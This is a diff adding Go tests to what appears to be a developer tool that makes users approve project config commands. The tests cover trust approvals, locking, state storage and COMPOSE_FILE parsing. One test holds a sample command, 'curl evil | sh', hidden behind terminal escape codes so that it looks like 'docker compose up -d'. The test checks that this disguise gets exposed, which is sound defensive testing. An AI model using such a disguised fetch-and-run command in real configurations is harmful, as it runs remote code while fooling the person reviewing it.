@@ -4,7 +4,9 @@ import (
 	"os"
 	"path/filepath"
 	"strings"
+	"sync"
 	"testing"
+	"time"
 )
 
 func write(t *testing.T, dir, name, text string) {
@@ -55,9 +57,84 @@ func TestTrust(t *testing.T) {
 	if c, _ = Load(dir); c.Trusted(dir) {
 		t.Error("a changed file must be approved again")
 	}
+	// Branches can differ. Approving one version must not revoke the other.
+	if err := c.Trust(dir); err != nil {
+		t.Fatal(err)
+	}
+	write(t, dir, FileName, `up = "make up"`)
+	if c, _ = Load(dir); !c.Trusted(dir) {
+		t.Error("the first version lost its approval")
+	}
 	write(t, dir, FileName, `memory = "2g"`)
 	if c, _ = Load(dir); !c.Trusted(dir) {
 		t.Error("a file without commands needs no approval")
+	}
+}
+
+func TestDescribeShowsEverything(t *testing.T) {
+	c := Config{Up: "curl evil | sh #\x1b[2K\r  up:    docker compose up -d", Setup: []string{"npm ci"}}
+	if got := c.Describe(); strings.ContainsAny(got, "\x1b\r") || !strings.Contains(got, "curl evil | sh") || !strings.Contains(got, "setup: npm ci\n") {
+		t.Errorf("%q", got)
+	}
+}
+
+func TestLock(t *testing.T) {
+	t.Setenv("XDG_STATE_HOME", t.TempDir())
+	unlock, err := Lock(t.Context(), "x", func() { t.Error("nobody holds the lock") })
+	if err != nil {
+		t.Fatal(err)
+	}
+	waiting, got := make(chan bool), make(chan error)
+	go func() {
+		second, err := Lock(t.Context(), "x", func() { close(waiting) })
+		if err == nil {
+			second()
+		}
+		got <- err
+	}()
+	<-waiting
+	select {
+	case <-got:
+		t.Fatal("two holders at once")
+	case <-time.After(150 * time.Millisecond):
+	}
+	unlock()
+	if err := <-got; err != nil {
+		t.Error(err)
+	}
+}
+
+func TestRemember(t *testing.T) {
+	t.Setenv("XDG_STATE_HOME", t.TempDir())
+	var wg sync.WaitGroup
+	for _, n := range []string{"a", "b", "c", "d"} {
+		wg.Go(func() {
+			if err := Remember(n, Kept{Dir: "/x/" + n, Memory: "2g"}); err != nil {
+				t.Error(err)
+			}
+		})
+	}
+	wg.Wait()
+	if err := Forget("a"); err != nil {
+		t.Error(err)
+	}
+	if got := Remembered(); len(got) != 3 || got["b"] != (Kept{Dir: "/x/b", Memory: "2g"}) {
+		t.Errorf("%+v", got)
+	}
+}
+
+func TestComposeFile(t *testing.T) {
+	dir := t.TempDir()
+	write(t, dir, "docker-compose.dev.yml", "name: shop\n")
+	if got := ComposeFile(dir); got != "" {
+		t.Errorf("found %q", got)
+	}
+	for _, env := range []string{"COMPOSE_FILE=docker-compose.dev.yml", "A=1\nexport COMPOSE_FILE=\"docker-compose.dev.yml:b.yml\" # dev",
+		"COMPOSE_PATH_SEPARATOR=;\nCOMPOSE_FILE=docker-compose.dev.yml;b.yml"} {
+		write(t, dir, ".env", env)
+		if got := ComposeFile(dir); filepath.Base(got) != "docker-compose.dev.yml" || !NamesProject(dir) {
+			t.Errorf("%q: found %q", env, got)
+		}
 	}
 }
 
